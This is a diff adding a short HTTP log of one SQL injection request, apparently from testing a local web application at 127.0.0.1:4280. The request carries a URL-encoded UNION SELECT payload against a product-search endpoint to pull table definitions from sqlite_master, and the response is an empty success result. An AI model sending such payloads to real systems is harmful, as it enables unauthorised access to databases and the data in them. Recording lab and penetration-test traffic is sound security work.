@@ -1,0 +1,11 @@
+# 2026-11-26T09:30:13.651928+00:00  target=http://127.0.0.1:4280
+# UNION SELECT over sqlite_master
+> GET http://127.0.0.1:4280/rest/products/search?q=qwert%27%29%29+UNION+SELECT+sql%2C+%272%27%2C%273%27%2C%274%27%2C%275%27%2C%276%27%2C%277%27%2C%278%27%2C%279%27%2C%2710%27+FROM+sqlite_master--
+> User-Agent: python-requests/2.34.2
+> Accept-Encoding: gzip, deflate
+> Accept: */*
+> Connection: keep-alive
+
+< HTTP 200  (0.047s)
+<
+{"status":"success","data":[]}
